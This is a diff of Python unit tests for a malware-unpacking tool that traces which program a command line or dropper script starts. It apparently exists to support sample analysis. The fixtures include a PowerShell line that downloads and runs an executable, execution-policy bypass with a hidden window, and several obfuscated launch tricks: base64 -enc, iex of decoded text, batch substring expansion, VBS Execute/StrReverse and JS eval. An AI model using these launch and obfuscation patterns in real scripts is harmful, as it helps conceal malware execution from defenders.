@@ -1,5 +1,6 @@
 """Which file a command line runs, what that program begins with, and how a sample's own restarts are followed."""
 
+import base64
 from hashlib import sha256
 from pathlib import Path
 import re
@@ -12,7 +13,8 @@ import unpack_child
 from tests.test_cli import pe_fixture
 from unpack import LayerWalker, Payload
 from unpack_oep import NothingUnpacked
-from unpack_start import Launch, Start, command_parts, command_steps, dll_invocation, script_commands, script_steps, split_command_line, started_as
+from unpack_script import World, command_contexts, command_parts, command_steps, script_commands, script_contexts, script_steps
+from unpack_start import Launch, Start, dll_invocation, split_command_line, started_as
 
 PATH = r"C:\My Files\a.exe"
 
@@ -40,7 +42,6 @@ class CommandLineTests(unittest.TestCase):
         runs = {PATH: "", f"{quoted} /s": " /s", "a.exe": "", r"%TEMP%\a.exe": "", f'cmd /c start "" {quoted}': "",
                 f'cmd.exe /c "{quoted} /s"': " /s", f"cmd /c ping -n 3 127.0.0.1 > nul & {PATH}": "",
                 rf'"C:\Windows\System32\rundll32.exe" {PATH},Start': "",
-                f'powershell -ExecutionPolicy Bypass -File "{PATH}"': "",
                 f"powershell Start-Process '{PATH}' -ArgumentList '-k 7'": " -k 7",
                 f"powershell -ep bypass -w hidden {PATH}": "", f"powershell -c \"$p='{PATH}'; Start-Process $p\"": "",
                 f"powershell -c \"iwr http://b.c/a.exe -OutFile '{PATH}'; & '{PATH}'\"": "",
@@ -58,6 +59,8 @@ class CommandLineTests(unittest.TestCase):
                         f"powershell -c \"$p='{PATH}'; Remove-Item $p\"", f"notepad.exe & {quoted}", f'cmd /c echo "x & {PATH}"'):
             self.assertEqual(launches(command), [], command)
         self.assertEqual(launches(f"powershell Start-Process tool.exe -ArgumentList '{PATH}'"), [])
+        # Windows PowerShell runs only .ps1 files with -File.
+        self.assertEqual(launches(f'powershell -ExecutionPolicy Bypass -File "{PATH}"'), [])
 
     def test_a_path_without_a_drive_counts_from_the_current_folder(self):
         for command, runs in ((r"tools\a.exe /x", True), (r".\tools\a.exe", True), (r"tools\a /x", True),
@@ -78,7 +81,7 @@ class CommandLineTests(unittest.TestCase):
                          ["C:\\Temp\\a.exe"])
         self.assertEqual(commands("go.vbs", 'p = "%TEMP%\\a.exe"\ns.Run """" & p & """ /q", 0, True'), ['"C:\\Temp\\a.exe" /q'])
         self.assertEqual(commands("go.js", r"""new ActiveXObject('Shell.Application').ShellExecute("C:\\Temp\\a.exe", '/q', "", "open", 0)"""),
-                         ["C:\\Temp\\a.exe /q"])
+                         ['"C:\\Temp\\a.exe" /q'])
         self.assertEqual(commands("go.ps1", "$p = 'C:\\Temp\\a.exe'\nStart-Process $p"), ["powershell Start-Process 'C:\\Temp\\a.exe'"])
         self.assertEqual(commands("go.txt", "C:\\Temp\\a.exe"), [])
 
@@ -137,6 +140,50 @@ class CommandLineTests(unittest.TestCase):
         for kind, source, expected in cases:
             with self.subTest(source=source):
                 self.assertEqual(reached(kind, source), expected)
+
+    def test_starts_are_read_through_the_ways_scripts_write_them(self):
+        folder = "C:\\Temp"
+
+        def expand(text):
+            return text.replace("%TEMP%", folder)
+
+        def started(kind, source):
+            """What of a.exe the script starts, with ? where that is open."""
+            found = []
+            for part, doubtful, cwd in script_contexts(f"{folder}\\go.{kind}", source.encode(), World(expand), "", folder):
+                for one, open_, where in command_contexts(part, World(expand), cwd):
+                    if hit := started_as(one, f"{folder}\\a.exe", where):
+                        found.append("?" * (doubtful or open_) + "a" + hit[0].partition('.exe"')[2])
+            return " ".join(found)
+
+        encoded = base64.b64encode("saps a.exe".encode("utf-16le")).decode()
+        cases = {
+            "batch expansion": ("bat", "set x=zza.EXEzz\nset /a n=1+1\ncall set y=%%x:~%n%,5%%\n%y:.EXE=%^.e^xe 5%%", "a 5%"),
+            "schtasks quotes": ("bat", "schtasks /create /tn x /tr \"'%TEMP%\\a.exe'\"", "a"),
+            "ps values": ("ps1", "$p = '{0}\\{1}' -f $env:TEMP, ('a' + '.exe')\nSt`art-Process $p", "a"),
+            "ps decoded": ("ps1", "$b = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('c2FwcyBhLmV4ZQ=='))\niex $b", "a"),
+            "ps encoded": ("bat", "powershell -enc " + encoded, "a"),
+            "ps objects": ("ps1", "$i = New-Object Diagnostics.ProcessStartInfo\n$i.FileName = 'a.exe'\n[Diagnostics.Process]::Start($i)\n"
+                                  "(New-Object -ComObject WScript.Shell).Run([IO.Path]::Combine($env:TEMP, 'a.exe'))", "a a"),
+            "ps splatting and blocks": ("ps1", "$s = @{FilePath='a.exe'; ArgumentList='/x'}\nforeach ($i in 1..3) { Start-Process @s }", "a /x"),
+            "vbs values": ("vbs", 'p = Replace(StrReverse("exe#a"), "#", ".")\ns.Run _\n chr(34) & p & chr(34) & " /q", 0', "a /q"),
+            "vbs executed text": ("vbs", 'Execute "CreateObject(""WScript.Shell"").Run ""a.exe"""', "a"),
+            "js values": ("js", "var s = w, p = ['a', String.fromCharCode(101,120,101)].join('.'); eval(\"s['Run'](p)\");", "a"),
+        }
+        for label, (kind, source, expected) in cases.items():
+            with self.subTest(label):
+                self.assertEqual(started(kind, source), expected)
+
+    def test_a_start_whose_program_cannot_be_told_stays_as_a_doubtful_step(self):
+        for kind, source in (("ps1", "Start-Process $x"), ("ps1", "& $x -y"), ("ps1", "Start-Process @s"), ("ps1", "iex $x"),
+                             ("ps1", "[Diagnostics.Process]::Start($x)"), ("ps1", "Invoke-Item (gci)[0]"), ("vbs", "s.Run x"),
+                             ("vbs", "Execute x"), ("js", "s.Run(x);"), ("js", "var c = 'eval(c)'; eval(c);"),
+                             ("bat", "cmd /c cmd /c cmd /c cmd /c cmd /c a.exe")):
+            with self.subTest(source=source):
+                steps = list(script_steps(f"C:\\Temp\\go.{kind}", source.encode(), str))
+                if kind == "bat":
+                    steps = [step for part, _ in steps for step in command_steps(part)]
+                self.assertTrue(steps and all(doubtful for _, doubtful in steps), steps)
 
     def test_a_dropped_program_finds_its_companions_and_its_arguments(self):
         program, data = "C:\\Temp\\two.exe", "C:\\Temp\\store.dat"
